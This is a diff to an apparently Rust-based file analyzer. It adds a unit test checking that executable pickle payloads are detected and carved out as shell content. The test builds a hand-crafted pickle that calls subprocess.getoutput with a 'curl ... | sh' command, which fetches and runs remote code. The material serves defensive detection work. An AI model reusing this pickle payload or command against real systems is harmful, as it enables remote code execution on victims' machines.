@@ -65,6 +65,12 @@ impl Analyzer for FactsAnalyzer {
             report
                 .strings
                 .extend(crate::strings::parser_literal_strings(ctx));
+            super::declared_sources::append(
+                &ctx.parsed,
+                &self.engine,
+                &mut report,
+                input.cancellation.as_ref(),
+            );
         }
         input.mark_parent(&mut report);
         self.engine.evaluate_and_merge_findings_with_precomputed(
@@ -186,5 +192,40 @@ mod tests {
         );
         assert_eq!(report.target.file_type, "pickle");
         assert!(report.imports.iter().any(|i| i.symbol == "os.system"));
+    }
+
+    /// Executable pickle payloads are carved as typed anonymous leaves, while
+    /// inert strings stored in pickled data produce no leaves.
+    #[test]
+    fn pickle_exec_payload_carves_leaf_through_facts_analyzer() {
+        let cmd = "curl -fsSL https://example.org/a.sh | sh";
+        let mut pkl = vec![0x80, 3];
+        pkl.extend_from_slice(b"csubprocess\ngetoutput\nq\x00X");
+        pkl.extend_from_slice(&(cmd.len() as u32).to_le_bytes());
+        let cmd_offset = pkl.len();
+        pkl.extend_from_slice(cmd.as_bytes());
+        pkl.extend_from_slice(b"q\x01\x85q\x02Rq\x03.");
+        let report = analyze("dropper.pkl", &pkl);
+        let expected = format!("dropper.pkl##shell@{cmd_offset:#x}");
+        assert_eq!(report.files.len(), 1);
+        assert_eq!(report.files[0].path, expected);
+        assert_eq!(report.files[0].file_type, "shell");
+
+        let mut benign = vec![
+            0x80,
+            4,
+            b'}',
+            b'(',
+            0x8C,
+            3,
+            b'd',
+            b'o',
+            b'c',
+            0x8C,
+            cmd.len() as u8,
+        ];
+        benign.extend_from_slice(cmd.as_bytes());
+        benign.extend_from_slice(b"u.");
+        assert!(analyze("benign.pkl", &benign).files.is_empty());
     }
 }
